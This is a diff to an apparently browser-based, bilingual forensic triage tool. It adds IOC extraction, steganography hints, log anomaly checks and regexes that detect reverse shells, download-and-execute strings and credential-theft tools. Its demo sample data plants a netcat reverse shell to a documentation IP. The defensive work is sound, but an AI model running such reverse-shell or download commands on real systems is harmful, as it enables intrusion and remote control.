@@ -54,6 +54,34 @@ function exif(u8){
 function pdfMeta(u8){
   var raw=new TextDecoder('latin1').decode(u8.subarray(0,2<<20)),res={};
   ['Author','Creator','Producer','CreationDate','ModDate','Title'].forEach(function(k){var m=raw.match(new RegExp('/'+k+'\\s*\\(([^)]*)\\)'));if(m)res[k]=m[1]});return res}
+function pngText(u8){var res={};if(u8[0]!==0x89||u8[1]!==0x50)return res;
+  var dv=new DataView(u8.buffer,u8.byteOffset,u8.byteLength),i=8,td=new TextDecoder('latin1');
+  while(i+8<u8.length){var ln=dv.getUint32(i),ty=String.fromCharCode(u8[i+4],u8[i+5],u8[i+6],u8[i+7]);
+    if(ty==='tEXt'){var ch=u8.subarray(i+8,i+8+ln),z=ch.indexOf(0);
+      if(z>0){var k=td.decode(ch.subarray(0,z)).slice(0,40),v=td.decode(ch.subarray(z+1)).slice(0,200);if(k&&v)res[k]=v}}
+    if(ty==='IEND')break;i+=12+ln}
+  return res}
+function entropy(u8){var c=new Array(256).fill(0),i;for(i=0;i<u8.length;i++)c[u8[i]]++;
+  var n=u8.length||1,e=0;for(i=0;i<256;i++)if(c[i]){var p=c[i]/n;e-=p*Math.log2(p)}return Math.round(e*100)/100}
+function trailingImage(u8,type){var i;
+  if(type.indexOf('JPEG')===0){for(i=u8.length-2;i>1;i--)if(u8[i]===0xff&&u8[i+1]===0xd9){var t=u8.length-(i+2);return t>16?t:0}}
+  if(type.indexOf('PNG')===0){for(i=u8.length-8;i>8;i--)if(u8[i]===0x49&&u8[i+1]===0x45&&u8[i+2]===0x4e&&u8[i+3]===0x44){var t2=u8.length-(i+8);return t2>16?t2:0}}
+  return 0}
+var IOC_IP=/\b(?!(?:0|127|169\.254|10|192\.168)\b)\d{1,3}(?:\.\d{1,3}){3}\b/g;
+var IOC_URL=/https?:\/\/[\w.-]+(?::\d+)?(?:\/[^\s'"<>)\u0000-\u001f]*)?/g;
+var IOC_MAIL=/\b[\w.+-]+@[\w-]+\.[\w.]{2,}\b/g;
+var SUSP=[[/powershell.{0,40}(-enc|-e |-ec|encodedcommand|downloadstring|iex)/i,'PowerShell download/encoded command'],
+[/\bnc(\.exe)?\s+-[a-z]*e\b|ncat.{0,20}-e/i,'netcat reverse shell'],
+[/\/bin\/(ba)?sh -[ci]/i,'shell invocation string'],
+[/\b(curl|wget)\b[^|\n]{0,80}\|\s*(ba)?sh/i,'download-and-execute string'],
+[/\b(mimikatz|sekurlsa|lsadump|psexec|procdump)\b/i,'credential-hack tool reference'],
+[/\b(cmd\.exe \/c|regsvr32|rundll32|mshta|certutil -decode|bitsadmin)\b/i,'living-off-the-land binary string']];
+function extractIocs(text){var out={ips:[],urls:[],emails:[],suspicious:[]},seen={};
+  (text.match(IOC_IP)||[]).forEach(function(x){if(!seen['i'+x]){seen['i'+x]=1;out.ips.push(x)}});
+  (text.match(IOC_URL)||[]).forEach(function(x){x=x.slice(0,150);if(!seen['u'+x]){seen['u'+x]=1;out.urls.push(x)}});
+  (text.match(IOC_MAIL)||[]).forEach(function(x){if(!seen['e'+x]){seen['e'+x]=1;out.emails.push(x)}});
+  SUSP.forEach(function(s){var m=text.match(s[0]);if(m)out.suspicious.push(s[1]+': '+m[0].slice(0,120))});
+  out.ips=out.ips.slice(0,10);out.urls=out.urls.slice(0,10);out.emails=out.emails.slice(0,5);return out}
 async function ooxml(u8){
   var res={};try{
     var dv=new DataView(u8.buffer,u8.byteOffset,u8.byteLength),e=-1;
@@ -123,7 +151,17 @@ function analyse(files,events){
     if(base[0]==='.'&&(f.kind==='script'||f.kind==='exe'))R.push(F('medium','HIDDEN_EXEC','ملف مخفي قابل للتنفيذ: '+f.path,'Hidden executable/script: '+f.path,f.type,f.path));
     if(/(^|\/)(tmp|temp|dev\/shm|var\/tmp)\//.test(f.path)&&(f.kind==='script'||f.kind==='exe'))R.push(F('high','EXEC_IN_TMP','تنفيذي/سكربت داخل مجلد مؤقت: '+f.path,'Executable/script in a temp folder: '+f.path,f.type,f.path));
     if(f.mtimeMs>now+86400000)R.push(F('medium','FUTURE_TS','تاريخ تعديل في المستقبل (احتمال تلاعب): '+f.path,'Modification time in the future (possible tampering): '+f.path,f.mtime,f.path));
-    if(f.meta&&f.meta.GPS)R.push(F('info','EXIF_GPS','صورة تحتوي موقع GPS: '+f.path,'Image contains GPS location: '+f.path,f.meta.GPS,f.path))});
+    if(f.meta&&f.meta.GPS)R.push(F('info','EXIF_GPS','صورة تحتوي موقع GPS: '+f.path,'Image contains GPS location: '+f.path,f.meta.GPS,f.path));
+    if(f.trailing)R.push(F('medium','STEG_APPEND','بيانات مُلحقة بعد نهاية الصورة (اشتباه إخفاء): '+f.path,'Data appended after the image end (steganography hint): '+f.path,f.trailing+' trailing bytes after the official end marker',f.path));
+    if(f.entropy!=null&&(f.kind==='image'||f.kind==='doc')&&f.size>51200&&f.entropy>7.2)R.push(F('low','STEG_ENTROPY','إنتروبيا عالية بشكل غير معتاد ('+f.entropy+'): '+f.path,'Unusually high entropy ('+f.entropy+'): '+f.path,'Compressed/encrypted content inside a document/image; review manually',f.path));
+    var susp=(f.iocs&&f.iocs.suspicious)||[];
+    if(susp.length)R.push(F(f.kind==='exe'?'high':'medium','SUSP_STRINGS','سلاسل مشبوهة داخل '+f.type+': '+f.path,'Suspicious strings inside '+f.type+': '+f.path,susp.slice(0,4).join(' | '),f.path))});
+  var hours={};events.forEach(function(e){if(e.ts)hours[e.ts.slice(0,13)]=(hours[e.ts.slice(0,13)]||0)+1});
+  Object.keys(hours).sort(function(a,b){return hours[b]-hours[a]}).slice(0,5).forEach(function(h){if(hours[h]>=50)R.push(F('medium','ACTIVITY_BURST','انفجار نشاط ('+hours[h]+' حدث) في الساعة '+h+':00','Activity burst ('+hours[h]+' events) at '+h+':00','A single hour holds an abnormal share of the log; review it closely',h))});
+  var night=events.filter(function(e){if(!e.ts)return false;var h=parseInt(e.ts.slice(11,13),10);return h>=0&&h<5&&(e.source==='auth'||e.source==='web')});
+  if(night.length>=5){var nb={};night.forEach(function(e){if(e.ip)nb[e.ip]=(nb[e.ip]||0)+1});
+    var ntop=Object.keys(nb).sort(function(a,b){return nb[b]-nb[a]}).slice(0,3).map(function(k){return k+' x'+nb[k]}).join(', ');
+    R.push(F('low','NIGHT_ACTIVITY','نشاط ليلي غير معتاد ('+night.length+' حدث بين 12 و 5 الفجر)','Unusual night activity ('+night.length+' events between 00:00 and 05:00)','Top sources: '+ntop))}
   var by={};files.forEach(function(f){if(f.sha256&&f.size>0)(by[f.sha256]=by[f.sha256]||[]).push(f.path)});
   Object.keys(by).forEach(function(h){var ps=by[h];if(ps.length>1)R.push(F('info','DUPLICATE','ملفات مكررة (نفس الهاش): '+ps.join(', '),'Duplicate files (same hash): '+ps.join(', '),h.slice(0,16),ps[0]))});
   var o={critical:0,high:1,medium:2,low:3,info:4};R.sort(function(a,b){return o[a.severity]-o[b.severity]});return R}
@@ -143,12 +181,20 @@ async function analyseFiles(list){
     if(file.size>MAX){files.push({path:path,size:file.size,type:'Skipped (too large for browser)',kind:'other',sha256:'',sha1:'',mtime:isoTs(file.lastModified),mtimeMs:file.lastModified,meta:{}});continue}
     var buf=await file.arrayBuffer(),u8=new Uint8Array(buf),s=sniff(u8);
     var sha256=hex(await crypto.subtle.digest('SHA-256',buf)),sha1=hex(await crypto.subtle.digest('SHA-1',buf)),meta={};
-    try{if(s[0].indexOf('JPEG')===0)meta=exif(u8);else if(s[0].indexOf('PDF')===0)meta=pdfMeta(u8);else if(s[0].indexOf('ZIP')===0)meta=await ooxml(u8)}catch(e){meta={_error:String(e)}}
-    files.push({path:path,size:file.size,type:s[0],kind:s[1],sha256:sha256,sha1:sha1,mtime:isoTs(file.lastModified),mtimeMs:file.lastModified,meta:meta});
+    try{if(s[0].indexOf('JPEG')===0)meta=exif(u8);else if(s[0].indexOf('PDF')===0)meta=pdfMeta(u8);else if(s[0].indexOf('ZIP')===0)meta=await ooxml(u8);else if(s[0].indexOf('PNG')===0)meta=pngText(u8)}catch(e){meta={_error:String(e)}}
+    var iocs={ips:[],urls:[],emails:[],suspicious:[]};
+    if(['exe','script','text','doc','data'].indexOf(s[1])>=0&&file.size<=8*1024*1024){
+      try{iocs=extractIocs(new TextDecoder('utf-8').decode(u8.subarray(0,8*1024*1024)))}catch(e){}}
+    files.push({path:path,size:file.size,type:s[0],kind:s[1],sha256:sha256,sha1:sha1,mtime:isoTs(file.lastModified),mtimeMs:file.lastModified,meta:meta,
+      entropy:entropy(u8.subarray(0,Math.min(u8.length,262144))),trailing:s[1]==='image'?trailingImage(u8,s[0]):0,iocs:iocs});
     if(s[1]==='text'&&file.size<=50*1024*1024)events=events.concat(parseLog(new TextDecoder('utf-8').decode(u8),path,year))}
   files.sort(function(a,b){return a.path<b.path?-1:1});
   var findings=analyse(files,events),tl=timeline(files,events);
-  state={case:$('caseid').value,generated:isoTs(Date.now()),files:files,findings:findings,timeline:tl,events:events.length};
+  var iocs=[],seen={};
+  files.forEach(function(f){var io=f.iocs||{};
+    [['ip','ips'],['url','urls'],['email','emails']].forEach(function(t){(io[t[1]]||[]).forEach(function(v){
+      var k=t[0]+v;if(!seen[k]){seen[k]=1;iocs.push({type:t[0],value:v,source:f.path})}})})});
+  state={case:$('caseid').value,generated:isoTs(Date.now()),files:files,findings:findings,timeline:tl,events:events.length,iocs:iocs.slice(0,500)};
   $('prog').textContent='';render()}
 function sevName(s){return {critical:T('حرج','Critical'),high:T('عالي','High'),medium:T('متوسط','Medium'),low:T('منخفض','Low'),info:T('معلومة','Info')}[s]}
 function render(){if(!state)return;$('out').hidden=false;
@@ -159,6 +205,7 @@ function render(){if(!state)return;$('out').hidden=false;
   sel.innerHTML='<option value="">'+T('كل المصادر','All sources')+'</option>'+Object.keys(srcs).map(function(s){return '<option>'+s+'</option>'}).join('');sel.value=cur;
   $('flb').innerHTML=state.files.map(function(f){var m=Object.keys(f.meta||{}).map(function(k){return k+': '+f.meta[k]}).join('\n');
     return '<tr><td class="mono">'+esc(f.path)+'</td><td>'+esc(f.type)+'</td><td>'+f.size+'</td><td class="mono">'+f.sha256+'</td><td class="mono">'+f.sha1+'</td><td class="mono" style="white-space:pre-wrap">'+esc(m)+'</td></tr>'}).join('');
+  $('iocb').innerHTML=(state.iocs||[]).length?state.iocs.map(function(x){return '<tr><td>'+esc(x.type)+'</td><td class="mono" dir="ltr" style="text-align:start">'+esc(x.value)+'</td><td class="mono">'+esc(x.source)+'</td></tr>'}).join(''):'<tr><td colspan="3">'+T('لا مؤشرات مستخرجة','No indicators extracted')+'</td></tr>';
   drawTl()}
 function drawTl(){var q=$('q').value.toLowerCase(),s=$('srcf').value;
   var rows=state.timeline.filter(function(e){return (!s||e.source===s)&&(!q||(e.ts+' '+e.code+' '+e.text+' '+e.ip+' '+e.user).toLowerCase().indexOf(q)>=0)});
@@ -197,7 +244,7 @@ function sample(){
   return [F2(a.join('\n')+'\n','evidence/var/log/auth.log'),F2(b.join('\n')+'\n','evidence/var/log/access.log'),F2('','evidence/home/admin/invoice.pdf.exe',exe),F2('','evidence/tmp/.x.sh',new TextEncoder().encode('#!/bin/sh\nnc -e /bin/sh 203.0.113.50 4444\n')),F2('','evidence/home/admin/report.pdf',exe),F2('hello','evidence/home/admin/notes.txt'),F2('hello','evidence/home/admin/notes_copy.txt')]}
 $('demo').onclick=function(){$('year').value=2026;go(sample())};
 $('q').oninput=function(){if(state)drawTl()};$('srcf').onchange=function(){if(state)drawTl()};
-$('tabs').onclick=function(e){var t=e.target.getAttribute('data-t');if(!t)return;Array.prototype.forEach.call($('tabs').children,function(b){b.classList.toggle('on',b===e.target)});['find','tl','files'].forEach(function(x){$('t-'+x).hidden=x!==t})};
+$('tabs').onclick=function(e){var t=e.target.getAttribute('data-t');if(!t)return;Array.prototype.forEach.call($('tabs').children,function(b){b.classList.toggle('on',b===e.target)});['find','tl','ioc','files'].forEach(function(x){$('t-'+x).hidden=x!==t})};
 $('dlJson').onclick=function(){if(state)dl('forensics-report.json','application/json',JSON.stringify(state,null,2))};
 $('dlCsv').onclick=function(){if(state)dl('timeline.csv','text/csv',csv([['timestamp_utc','source','type','ip','user','details']].concat(state.timeline.map(function(e){return [e.ts,e.source,e.code,e.ip,e.user,e.text]}))))};
 $('dlHash').onclick=function(){if(state)dl('hashes.csv','text/csv',csv([['path','size','sha256','sha1','type']].concat(state.files.map(function(f){return [f.path,f.size,f.sha256,f.sha1,f.type]}))))};
